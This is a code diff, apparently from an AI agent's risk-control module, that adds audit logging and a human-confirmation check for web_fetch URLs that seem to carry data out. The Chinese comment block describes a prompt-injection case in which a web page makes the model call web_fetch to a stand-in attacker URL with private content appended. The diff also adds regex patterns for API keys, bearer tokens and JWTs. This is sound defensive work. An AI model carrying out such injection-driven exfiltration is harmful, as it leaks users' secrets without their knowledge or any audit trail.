@@ -349,6 +349,58 @@ TASK_RISK_PATTERNS = (
 TASK_CONFIRM_LEVELS = frozenset({TASK_CRITICAL})
 
 
+# ============================================================
+# v4.324.0 P1-17：联网读取的外泄面
+# ============================================================
+# web_fetch 按 READ 分类：任何模式放行、高风险任务也不确认、审计账本不记。
+# 本机 / 内网地址已由 search.http_get 拦（字面 + DNS + 对端 IP + 逐跳重定向），
+# 但「把数据拼进公网 URL 发出去」不归它管：网页里一句注入就能让模型调
+# web_fetch("https://攻击者/?d=<刚读到的私密内容>")，整个过程不弹窗、不留痕。
+# 两件事：① 这类工具进审计账本（量不大，值得留痕）；
+#         ② URL 看起来夹带了数据 → 强制人工确认（规则见 egress_payload_reason）。
+EGRESS_AUDIT_TOOLS = frozenset({"web_fetch"})
+EGRESS_URL_MAX = 512           # 整条 URL 超过就问
+EGRESS_QUERY_MAX = 200         # 查询串超过就问（搜索结果里的跳转链接也可能触发，宁可多问）
+EGRESS_BLOB_MIN = 100          # 单段 base64 / 十六进制样的数据块达到就问（slug 带连字符，不算）
+_EGRESS_BLOB_RE = re.compile(r"[A-Za-z0-9+/=_]{%d,}" % EGRESS_BLOB_MIN)
+_EGRESS_SECRET_RE = re.compile(
+    r"(?:sk-[A-Za-z0-9_\-]{16,}|Bearer\s+[A-Za-z0-9._\-]{16,}|"
+    r"eyJ[A-Za-z0-9_\-]{10,}\.[A-Za-z0-9_\-]{10,}|AKIA[0-9A-Z]{16})")
+
+
+def egress_payload_reason(url):
+    """URL 里像不像夹带了数据。像 → 返回原因（给确认框看）；不像 → ""。
+
+    纯字符串判断，不发网络。宁可多问一次，不可让数据静默出门。
+    """
+    s = url if isinstance(url, str) else ("" if url is None else str(url))
+    s = s.strip()
+    if not s:
+        return ""
+    try:
+        from urllib.parse import urlsplit, unquote
+        parts = urlsplit(s)
+        decoded = unquote(s)
+    except Exception:
+        return "网址无法解析"
+    if _EGRESS_SECRET_RE.search(decoded):
+        return "网址里有疑似密钥 / 令牌"
+    if len(s) > EGRESS_URL_MAX:
+        return "网址过长（%d 字符）" % len(s)
+    q = parts.query or ""
+    if len(q) > EGRESS_QUERY_MAX:
+        return "查询参数过长（%d 字符）" % len(q)
+    segs = (parts.path or "").split("/") + re.split(r"[&=;]", q)
+    for seg in segs:
+        try:
+            seg = unquote(seg)
+        except Exception:
+            pass
+        if _EGRESS_BLOB_RE.search(seg):
+            return "网址里有一大段编码数据"
+    return ""
+
+
 def task_risk_level(text):
     """给一段任务描述（通常是首条用户原话）判定任务风险等级。
 
